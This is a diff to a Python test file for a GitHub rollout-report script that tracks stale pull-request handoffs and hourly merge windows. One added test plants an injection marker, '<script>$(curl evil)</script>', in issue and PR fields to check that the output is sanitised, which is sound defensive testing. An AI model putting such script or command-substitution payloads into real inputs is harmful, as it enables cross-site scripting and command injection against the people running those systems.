@@ -425,12 +425,12 @@ def test_decide_writes_output_and_skips_schedule_lookup(monkeypatch, tmp_path):
     assert output.read_text(encoding="utf-8").splitlines()[-1] == "scan=true"
 
 
-def report_fixture(rows, monkeypatch, tmp_path, event="schedule", *, broken_path=None):
+def report_fixture(rows, monkeypatch, tmp_path, event="schedule", *, broken_path=None, now=REPORT_TIME, pulls=()):
     output = tmp_path / "github_output.txt"
     history = [
-        audit_run(30, event, REPORT_TIME, conclusion=None, status="in_progress"),
-        audit_run(20, "workflow_dispatch", REPORT_TIME - timedelta(minutes=5)),
-        audit_run(10, "schedule", REPORT_TIME - timedelta(hours=1 if event == "schedule" else 12)),
+        audit_run(30, event, now, conclusion=None, status="in_progress"),
+        audit_run(20, "workflow_dispatch", now - timedelta(minutes=5)),
+        audit_run(10, "schedule", now - timedelta(hours=1 if event == "schedule" else 12)),
     ]
     issues = [dict(item, number=num) for num, item in sorted(rows.items(), reverse=True)]
 
@@ -446,7 +446,7 @@ def report_fixture(rows, monkeypatch, tmp_path, event="schedule", *, broken_path
         if path.startswith("actions/workflows/main.yml/runs"):
             return {"workflow_runs": [dict(run("success", "abcdef0"), id=123)]}
         if path.startswith("pulls?state=closed"):
-            return [{"number": 1234, "merged_at": (NOW - timedelta(minutes=55)).isoformat()}]
+            return [{"number": 1234, "merged_at": (NOW - timedelta(minutes=55)).isoformat()}, *pulls]
         raise AssertionError(f"unexpected path: {path}")
 
     monkeypatch.setattr(v2_rollout, "_read", fake_read)
@@ -525,6 +525,74 @@ def test_startup_paths_and_shared_split_child_cohort(rows, monkeypatch, capsys, 
     assert "#5400 missing cohort label." in rollout.split("### Inspect")[1]
     assert "V2 starts 1: [#5401]" in movement
     assert "V2 merges 1: [#5401]" in movement
+
+
+def routing_pr(source: int, updated: datetime, *, created: str = STALE, merged: datetime | None = None, **extra) -> dict:
+    row = dict(
+        issue("orch:state/review", body=f"Fixes #{source}"),
+        created_at=created,
+        updated_at=updated.isoformat(),
+        pull_request={"merged_at": merged.isoformat() if merged else None},
+    )
+    return dict(row, state="closed" if merged else "open", **extra)
+
+
+def stale_sections(summary: str) -> tuple[str, list[str]]:
+    inspect = summary.split("### Inspect", 1)[1].split("## Factory V2 flow", 1)[0]
+    stale = summary.split("### Stale handoffs over two hours", 1)[1].split("###", 1)[0]
+    return inspect, [line for line in stale.splitlines() if line]
+
+
+def test_report_uses_observation_time_for_stale_handoffs_and_boundary(rows, monkeypatch, capsys, tmp_path):
+    rows[5321] = issue("priority:p1", "factory:ready", "factory:v2")
+    rows[5322] = issue("priority:p1", "factory:ready", "factory:v2")
+    rows[6321] = routing_pr(5321, NOW - timedelta(hours=1, minutes=50))
+    rows[6322] = routing_pr(5322, REPORT_TIME - timedelta(hours=2))
+    report_fixture(rows, monkeypatch, tmp_path)
+    assert v2_rollout.report(now=REPORT_TIME) == 0
+    summary = capsys.readouterr().out
+    inspect, stale = stale_sections(summary)
+    url = "https://github.com/maxharris1/factory/pull/"
+    assert "PR #6321 quiet for over two hours" in inspect
+    assert stale == [f"- [#6321]({url}6321) for #5321 quiet 2h, holds no routing work"]
+    assert "#6322" not in inspect
+    assert f"- Active 2: #5321 [#6321]({url}6321), #5322 [#6322]({url}6322)" in summary
+
+
+def test_report_late_hour_fallback_scan_aligns_stale_handoffs_and_keeps_hour_window(rows, monkeypatch, capsys, tmp_path):
+    now = NOW.replace(minute=55, microsecond=250000)
+    marker = "<script>$(curl evil)</script>"
+    for number in range(5321, 5325):
+        rows[number] = issue("priority:p1", "factory:ready", "factory:v2")
+    rows[5321]["body"] = marker
+    rows[6321] = routing_pr(
+        5321,
+        NOW - timedelta(hours=1, minutes=20),
+        title=f"#5321: {marker}",
+        body=f"Fixes #5321\n{marker}",
+        labels=[{"name": "orch:state/review"}, {"name": marker}],
+    )
+    rows[6322] = routing_pr(5322, now - timedelta(hours=2))
+    after = (NOW + timedelta(minutes=5)).isoformat()
+    rows[6323] = routing_pr(5323, NOW + timedelta(minutes=10), created=after)
+    rows[6324] = routing_pr(5324, NOW + timedelta(minutes=10), created=after, merged=NOW + timedelta(minutes=10))
+    inside = (NOW - timedelta(minutes=30)).isoformat()
+    rows[6325] = routing_pr(5324, NOW - timedelta(minutes=15), created=inside, merged=NOW - timedelta(minutes=15))
+    late = {"number": 1300, "merged_at": (NOW + timedelta(minutes=12)).isoformat()}
+    report_fixture(rows, monkeypatch, tmp_path, "push", now=now, pulls=[late])
+    assert v2_rollout.report(now=now) == 0
+    summary = capsys.readouterr().out
+    inspect, stale = stale_sections(summary)
+    url = "https://github.com/maxharris1/factory/pull/"
+    assert "PR #6321 quiet for over two hours" in inspect
+    assert stale == [f"- [#6321]({url}6321) for #5321 quiet 2h, holds no routing work"]
+    assert "#6322" not in inspect and "#6323" not in inspect
+    assert f"#5321 [#6321]({url}6321)" in summary.split("- Active", 1)[1].splitlines()[0]
+    assert "## Factory V2 flow 2026-12-13 23:00–00:00 UTC" in summary
+    assert f"- V2 starts 1: [#6325]({url}6325)\n" in summary
+    assert f"- V2 merges 1: [#6325]({url}6325)\n" in summary
+    assert f"- All-repo merges 2: [#1234]({url}1234), [#6325]({url}6325)\n" in summary
+    assert "curl" not in summary and "script" not in summary
 
 
 def test_workflow_separates_report_from_exception_flag():
